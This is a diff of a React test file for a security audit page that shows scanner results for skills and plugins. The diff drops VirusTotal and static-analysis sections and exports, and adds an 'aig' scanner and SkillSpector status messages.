           checkedAt: Date.now(),
           issues: [],
         }}
-        vtAnalysis={{ status: "pending", checkedAt: Date.now() }}
       />,
     );
 
@@ -608,8 +736,8 @@ describe("SecurityScanResults static guidance", () => {
     expect(outcomeRow?.textContent).not.toContain("Pending");
     expect(outcomeRow?.textContent).not.toContain("Malicious");
     expect(
-      screen.getByText("VirusTotal findings are pending for this skill version."),
-    ).toBeTruthy();
+      screen.queryByText("VirusTotal findings are pending for this skill version."),
+    ).toBeNull();
     expect(screen.queryByText("No SkillSpector findings.")).toBeNull();
     expect(screen.getByText("Vulnerability Patterns")).toBeTruthy();
     expect(screen.getByText("Prompt Injection")).toBeTruthy();
@@ -745,7 +873,7 @@ describe("SecurityScanResults static guidance", () => {
     ).toBeNull();
   });
 
-  it("adds in-page permalinks to dedicated ClawScan findings", () => {
+  it("does not render legacy ClawScan finding permalinks on audit pages", () => {
     render(
       <SecurityAuditPage
         entity={{
@@ -759,16 +887,13 @@ describe("SecurityScanResults static guidance", () => {
       />,
     );
 
-    const permalink = screen.getByRole("link", {
+    const permalink = screen.queryByRole("link", {
       name: "Link to ASI03: Identity and Privilege Abuse",
     });
-    expect(permalink.textContent).toBe("#");
-    expect(permalink.getAttribute("href")).toBe(
-      "#clawscan-finding-asi03-identity-and-privilege-abuse-1",
-    );
+    expect(permalink).toBeNull();
     expect(
       document.getElementById("clawscan-finding-asi03-identity-and-privilege-abuse-1"),
-    ).toBeTruthy();
+    ).toBeNull();
   });
 
   it("does not prompt publishers to add notes on review ClawScan reports", () => {
@@ -790,7 +915,7 @@ describe("SecurityScanResults static guidance", () => {
     expect(screen.queryByText(/to give this audit context on these findings/i)).toBeNull();
   });
 
-  it("keeps plugin audit metadata focused while preserving hash links", () => {
+  it("keeps plugin audit metadata focused without VirusTotal hash links", () => {
     render(
       <SecurityAuditPage
         entity={{
@@ -813,9 +938,29 @@ describe("SecurityScanResults static guidance", () => {
     expect(screen.getByText("Version")).toBeTruthy();
     expect(screen.queryByText("Hash")).toBeNull();
     expect(screen.queryByText("seeded-plugin-hash")).toBeNull();
-    expect(screen.getByRole("link", { name: /View on VirusTotal/i }).getAttribute("href")).toBe(
-      "https://www.virustotal.com/gui/file/seeded-plugin-hash",
+    expect(screen.queryByRole("link", { name: /VirusTotal/i })).toBeNull();
+  });
+
+  it("does not show SkillSpector as pending for plugins without bundled skills", () => {
+    render(
+      <SecurityAuditPage
+        entity={{
+          kind: "plugin",
+          title: "Matrix",
+          name: "@openclaw/matrix",
+          version: "2026.6.10",
+          detailPath: "/plugins/@openclaw/matrix",
+        }}
+        skillSpectorApplicable={false}
+      />,
     );
+
+    expect(
+      screen.getByText(
+        "SkillSpector was not run because this plugin release contains no bundled skills.",
+      ),
+    ).toBeTruthy();
+    expect(screen.queryByText("SkillSpector findings are pending for this release.")).toBeNull();
   });
 
   it("renders latest audit timestamps deterministically for hydration", () => {
@@ -835,215 +980,32 @@ describe("SecurityScanResults static guidance", () => {
       />,
     );
 
-    expect(screen.getByText("Jan 2, 2024 at 3:04 AM UTC")).toBeTruthy();
+    expect(screen.getByText("Jan 2, 2024 · 3:04 AM UTC")).toBeTruthy();
   });
 
-  it("shows VirusTotal reports in the shared scanner report shell", () => {
+  it.each(["skill", "plugin"] as const)("keeps VirusTotal out of %s audits", (kind) => {
     const { container } = render(
       <SecurityAuditPage
         entity={{
-          kind: "skill",
+          kind,
           title: "Hash Guard",
           name: "hash-guard",
           version: "1.2.3",
           detailPath: "/local/hash-guard",
         }}
         sha256hash="abc123"
-        vtAnalysis={{
+        llmAnalysis={{
           status: "clean",
-          verdict: "benign",
-          source: "engines",
-          engineStats: { malicious: 0, suspicious: 0, harmless: 4, undetected: 58 },
-          checkedAt: Date.now(),
+          summary: "No ClawScan issues.",
+          checkedAt: Date.UTC(2024, 0, 2, 3, 4),
         }}
       />,
     );
-
-    expect(screen.getByRole("heading", { name: "Hash Guard" })).toBeTruthy();
-    expect(
-      screen.getByText("Security checks across malware telemetry and agentic risk"),
-    ).toBeTruthy();
+    expect(container.textContent).not.toMatch(/VirusTotal|vendors flagged/i);
+    expect(container.querySelector('a[href*="virustotal.com"]')).toBeNull();
     expect(screen.getByRole("heading", { name: "Overview" })).toBeTruthy();
-    expect(screen.getByText("62/62 vendors flagged this skill as clean.")).toBeTruthy();
-    expect(screen.queryByLabelText("VirusTotal findings")).toBeNull();
-    expect(screen.getByRole("heading", { name: "Security Audit Metadata" })).toBeTruthy();
-    expect(screen.getByRole("link", { name: /View on VirusTotal/i }).getAttribute("href")).toBe(
-      "https://www.virustotal.com/gui/file/abc123",
-    );
-    expect(screen.queryByRole("heading", { name: /Findings/i })).toBeNull();
-    expect(screen.queryByText("ASI03: Identity and Privilege Abuse")).toBeNull();
-    expect(screen.queryByText("Scanner verdict")).toBeNull();
-    expect(screen.queryByText("Artifact")).toBeNull();
-    expect(
-      Array.from(container.querySelectorAll(".security-report-main > section h2")).map((node) =>
-        node.textContent?.trim(),
-      ),
-    ).toEqual(["Overview", "SkillSpector", "VirusTotal"]);
-  });
-
-  it("summarizes completed engine-only VirusTotal scans", () => {
-    render(
-      <SecurityAuditPage
-        entity={{
-          kind: "skill",
-          title: "Hash Guard",
-          name: "hash-guard",
-          version: "1.2.3",
-          detailPath: "/local/hash-guard",
-        }}
-        sha256hash="abc123"
-        vtAnalysis={{
-          status: "clean",
-          source: "engines",
-          engineStats: { malicious: 0, suspicious: 0, harmless: 2, undetected: 60 },
-          checkedAt: Date.now(),
-        }}
-      />,
-    );
-
-    expect(screen.getByRole("heading", { name: "Overview" })).toBeTruthy();
-    expect(screen.getByText("62/62 vendors flagged this skill as clean.")).toBeTruthy();
-    expect(screen.queryByLabelText("VirusTotal findings")).toBeNull();
-    expect(screen.queryByText(/No VirusTotal analysis has been recorded/i)).toBeNull();
-  });
-
-  it("summarizes non-zero VirusTotal detection counts in normal prose", () => {
-    const { rerender } = render(
-      <SecurityAuditPage
-        entity={{
-          kind: "skill",
-          title: "Hash Guard",
-          name: "hash-guard",
-          version: "1.2.3",
-          detailPath: "/local/hash-guard",
-        }}
-        sha256hash="abc123"
-        vtAnalysis={{
-          status: "malicious",
-          source: "engines",
-          engineStats: { malicious: 2, suspicious: 1, harmless: 3, undetected: 58 },
-          checkedAt: Date.now(),
-        }}
-      />,
-    );
-
-    expect(
-      screen.getByText(
-        "2/64 vendors flagged this skill as malicious, 1/64 flagged it as suspicious, and 61/64 flagged it as clean.",
-      ),
-    ).toBeTruthy();
-    expect(screen.queryByLabelText("VirusTotal findings")).toBeNull();
-    expect(screen.queryByText("Harmless")).toBeNull();
-    expect(screen.queryByText("Undetected")).toBeNull();
-
-    rerender(
-      <SecurityAuditPage
-        entity={{
-          kind: "plugin",
-          title: "Plugin Guard",
-          name: "plugin-guard",
-          version: "1.2.3",
-          detailPath: "/plugins/plugin-guard",
-        }}
-        sha256hash="abc123"
-        vtAnalysis={{
-          status: "suspicious",
-          source: "engines",
-          engineStats: { malicious: 0, suspicious: 1, harmless: 3, undetected: 60 },
-          checkedAt: Date.now(),
-        }}
-      />,
-    );
-
-    expect(
-      screen.getByText(
-        "1/64 vendors flagged this plugin as suspicious, and 63/64 flagged it as clean.",
-      ),
-    ).toBeTruthy();
-  });
-
-  it("avoids denominator prose for partial VirusTotal engine stats", () => {
-    render(
-      <SecurityAuditPage
-        entity={{
-          kind: "skill",
-          title: "Hash Guard",
-          name: "hash-guard",
-          version: "1.2.3",
-          detailPath: "/local/hash-guard",
-        }}
-        sha256hash="abc123"
-        vtAnalysis={{
-          status: "suspicious",
-          source: "engines",
-          engineStats: { suspicious: 1 },
-          checkedAt: Date.now(),
-        }}
-      />,
-    );
-
-    expect(screen.getByText("1 vendor flagged this skill as suspicious.")).toBeTruthy();
-    expect(screen.queryByText("1/1 vendors flagged this skill as suspicious.")).toBeNull();
-  });
-
-  it("renders VirusTotal undetected-only fallback as pass", () => {
-    render(
-      <SecurityAuditPage
-        entity={{
-          kind: "plugin",
-          title: "Opik",
-          name: "@opik/opik-openclaw",
-          version: "0.2.14",
-          detailPath: "/plugins/@opik/opik-openclaw",
-        }}
-        sha256hash="abc123"
-        vtAnalysis={{
-          status: "clean",
-          verdict: "undetected-only-fallback",
-          analysis:
-            "VirusTotal reported no malicious or suspicious engine hits. ClawHub promoted this source-linked package after clean LLM and clean static scans.",
-          source: "engines-undetected-fallback",
-          checkedAt: Date.now(),
-        }}
-        llmAnalysis={{ status: "clean", summary: "No ClawScan issues.", checkedAt: 1 }}
-      />,
-    );
-
-    expect(screen.getByRole("heading", { name: "VirusTotal" })).toBeTruthy();
     expect(screen.getByText("Pass")).toBeTruthy();
-    expect(screen.getByText("No VirusTotal findings")).toBeTruthy();
-    expect(screen.queryByText("undetected-only-fallback")).toBeNull();
-  });
-
-  it("treats legacy non-engine VirusTotal text as neutral and hidden", () => {
-    render(
-      <SecurityAuditPage
-        entity={{
-          kind: "skill",
-          title: "SkillScan",
-          name: "skillscan",
-          version: "1.1.6",
-          detailPath: "/tokauthai/skillscan",
-        }}
-        sha256hash="abc123"
-        vtAnalysis={{
-          status: "suspicious",
-          analysis: "Type: OpenClaw Skill Name: skillscan Version: 1.1.6 raw AI context",
-          source: "legacy-ai",
-          checkedAt: Date.now(),
-        }}
-      />,
-    );
-
-    expect(
-      screen.getByText("Security checks across malware telemetry and agentic risk"),
-    ).toBeTruthy();
-    expect(screen.queryByText("Pass")).toBeNull();
-    expect(screen.getByRole("heading", { name: "Overview" })).toBeTruthy();
-    expect(screen.queryByText(/multi-engine malware detections/i)).toBeNull();
-    expect(screen.queryByRole("heading", { name: /Findings/ })).toBeNull();
-    expect(screen.queryByText(/raw AI context/i)).toBeNull();
-    expect(screen.getByText("No VirusTotal findings")).toBeTruthy();
+    expect(screen.getByText("Jan 2, 2024 · 3:04 AM UTC")).toBeTruthy();
   });
 
   it("keeps static analysis reports out of the public scanner report shell", () => {
@@ -1060,9 +1022,7 @@ describe("SecurityScanResults static guidance", () => {
     );
 
     expect(screen.getByRole("heading", { name: "Pattern Guard" })).toBeTruthy();
-    expect(
-      screen.getByText("Security checks across malware telemetry and agentic risk"),
-    ).toBeTruthy();
+    expect(screen.getByText("Security checks for vulnerabilities and agentic risk")).toBeTruthy();
     expect(screen.getByRole("heading", { name: "Overview" })).toBeTruthy();
     expect(screen.queryByText("Static analysis")).toBeNull();
     expect(screen.queryByText("Pattern checks found a network request.")).toBeNull();
@@ -1081,7 +1041,7 @@ describe("SecurityScanResults static guidance", () => {
       Array.from(container.querySelectorAll(".security-report-main > section h2")).map((node) =>
         node.textContent?.trim(),
       ),
-    ).toEqual(["Overview", "SkillSpector", "VirusTotal"]);
+    ).toEqual(["Overview", "SkillSpector"]);
   });
 
   it("builds a security audit ZIP with scanner outcome files", () => {
@@ -1094,19 +1054,17 @@ describe("SecurityScanResults static guidance", () => {
         detailPath: "/local/pattern-guard",
       },
       sha256hash: "a".repeat(64),
+      aigAnalysis,
       llmAnalysis: clawScanAnalysis,
       skillSpectorAnalysis,
-      staticScan,
-      vtAnalysis,
       exportedAt: "2026-06-02T15:00:00.000Z",
     };
 
     expect(buildSecurityAuditExportEntries(input).map((entry) => entry.path)).toEqual([
       "manifest.json",
       "clawscan.json",
+      "aig.json",
       "skillspector.json",
-      "static-analysis.json",
-      "virustotal.json",
     ]);
 
     const zipEntries = unzipSync(buildSecurityAuditExportZip(input));
@@ -1114,53 +1072,22 @@ describe("SecurityScanResults static guidance", () => {
 
     expect(Object.keys(zipEntries).sort()).toEqual([
       "README.md",
+      "aig.json",
       "clawscan.json",
       "manifest.json",
       "skillspector.json",
-      "static-analysis.json",
-      "virustotal.json",
     ]);
     expect(JSON.parse(decode("manifest.json")).scanners).toEqual({
+      aig: "malicious",
       clawscan: "suspicious",
       skillspector: "suspicious",
-      staticAnalysis: "suspicious",
-      virustotal: "suspicious",
     });
+    expect(decode("README.md")).not.toMatch(/VirusTotal|static-analysis/);
+    expect(JSON.parse(decode("aig.json")).findings[0].ruleId).toBe("T04");
     expect(JSON.parse(decode("skillspector.json")).issues[0].issueId).toBe("SDI-1");
-    expect(JSON.parse(decode("static-analysis.json")).findings[0].code).toBe(
-      "static.network_request",
-    );
-    expect(JSON.parse(decode("virustotal.json")).engineStats.malicious).toBe(1);
   });
 
-  it("shows plugins with legacy ClawScan analysis in the new ClawScan report shell", () => {
-    render(
-      <SecurityAuditPage
-        entity={{
-          kind: "plugin",
-          title: "Plugin Guard",
-          name: "plugin-guard",
-          version: "2.0.0",
-          detailPath: "/plugins/plugin-guard",
-        }}
-        llmAnalysis={legacyClawScanAnalysis}
-      />,
-    );
-
-    expect(screen.getByRole("heading", { name: "Plugin Guard" })).toBeTruthy();
-    expect(
-      screen.getByText("Security checks across malware telemetry and agentic risk"),
-    ).toBeTruthy();
-    expect(screen.getByText("Legacy plugin analysis summary.")).toBeTruthy();
-    expect(screen.getByText("Legacy plugin guidance.")).toBeTruthy();
-    expect(screen.getByRole("heading", { name: "Overview" })).toBeTruthy();
-    expect(screen.getByRole("heading", { name: "Security Audit Metadata" })).toBeTruthy();
-    expect(screen.queryByText("[legacy.rule] expected: Legacy finding text.")).toBeNull();
-    expect(screen.queryByText("Review Dimensions")).toBeNull();
-    expect(screen.queryByText("Purpose & Capability")).toBeNull();
-  });
-
-  it("shows skills with legacy-only ClawScan analysis in the new ClawScan report shell", () => {
+  it("does not render a scanner section for legacy-only ClawScan analysis", () => {
     const { container } = render(
       <SecurityAuditPage
         entity={{
@@ -1175,17 +1102,24 @@ describe("SecurityScanResults static guidance", () => {
     );
 
     expect(screen.getByRole("heading", { name: "Legacy Skill" })).toBeTruthy();
-    expect(
-      screen.getByText("Security checks across malware telemetry and agentic risk"),
-    ).toBeTruthy();
+    expect(screen.getByText("Security checks for vulnerabilities and agentic risk")).toBeTruthy();
     expect(screen.getByText("Legacy plugin analysis summary.")).toBeTruthy();
     expect(screen.getByRole("heading", { name: "Overview" })).toBeTruthy();
+    expect(screen.queryByRole("heading", { name: "Risk analysis" })).toBeNull();
+    expect(screen.queryByRole("heading", { name: "Static analysis" })).toBeNull();
     expect(screen.getByRole("heading", { name: "Security Audit Metadata" })).toBeTruthy();
     expect(screen.queryByText("Review Dimensions")).toBeNull();
     expect(screen.queryByText("Purpose & Capability")).toBeNull();
+    expect(screen.queryByText("[legacy.rule] expected: Legacy finding text.")).toBeNull();
     expect(
-      container.querySelector('nav[aria-label="Breadcrumb"] a[href="/user/local"]'),
-    ).toBeTruthy();
+      Array.from(container.querySelectorAll(".security-report-main > section h2")).map((node) =>
+        node.textContent?.trim(),
+      ),
+    ).toEqual(["Overview", "SkillSpector"]);
+    expect(screen.getByRole("link", { name: "Back to skill" }).getAttribute("href")).toBe(
+      "/local/legacy-skill",
+    );
+    expect(screen.queryByRole("navigation", { name: "Breadcrumb" })).toBeNull();
   });
 
   it("shows only SkillSpector pending when no agentic-risk source exists yet", () => {
@@ -1202,14 +1136,12 @@ describe("SecurityScanResults static guidance", () => {
     );
 
     expect(screen.getByRole("heading", { name: "Pending Skill" })).toBeTruthy();
-    expect(
-      screen.getByText("Security checks across malware telemetry and agentic risk"),
-    ).toBeTruthy();
+    expect(screen.getByText("Security checks for vulnerabilities and agentic risk")).toBeTruthy();
     expect(screen.getAllByText("Pending").length).toBeGreaterThan(0);
-    expect(screen.getByText("No risk analysis has been recorded yet.")).toBeTruthy();
+    expect(screen.getByText("No security analysis has been recorded yet.")).toBeTruthy();
     expect(
-      screen.getByText("VirusTotal findings are pending for this skill version."),
-    ).toBeTruthy();
+      screen.queryByText("VirusTotal findings are pending for this skill version."),
+    ).toBeNull();
     expect(screen.queryByText("Static analysis")).toBeNull();
     expect(screen.queryByText("Static analysis findings are pending for this release.")).toBeNull();
     expect(screen.queryByText("No VirusTotal findings")).toBeNull();
@@ -1228,7 +1160,7 @@ describe("SecurityScanResults static guidance", () => {
     expect(screen.getByRole("heading", { name: "Security Audit Metadata" })).toBeTruthy();
   });
 
-  it("shows only legacy Risk analysis when legacy agentic-risk findings exist without SkillSpector", () => {
+  it("does not add a Risk analysis section for legacy agentic-risk findings", () => {
     const { container } = render(
       <SecurityAuditPage
         entity={{
@@ -1242,8 +1174,8 @@ describe("SecurityScanResults static guidance", () => {
       />,
     );
 
-    expect(screen.getByRole("heading", { name: "Risk analysis" })).toBeTruthy();
-    expect(screen.queryByRole("heading", { name: "SkillSpector" })).toBeNull();
+    expect(screen.queryByRole("heading", { name: "Risk analysis" })).toBeNull();
+    expect(screen.getByRole("heading", { name: "SkillSpector" })).toBeTruthy();
     expect(
       screen.queryByText(/Legacy ClawScan findings remain available under Risk analysis/i),
     ).toBeNull();
@@ -1251,7 +1183,7 @@ describe("SecurityScanResults static guidance", () => {
       Array.from(container.querySelectorAll(".security-report-main > section h2")).map((node) =>
         node.textContent?.trim(),
       ),
-    ).toEqual(["Overview", "VirusTotal", "Risk analysis"]);
+    ).toEqual(["Overview", "SkillSpector"]);
   });
 
   it("lets skill managers enqueue a security rescan from the audit sidebar", async () => {
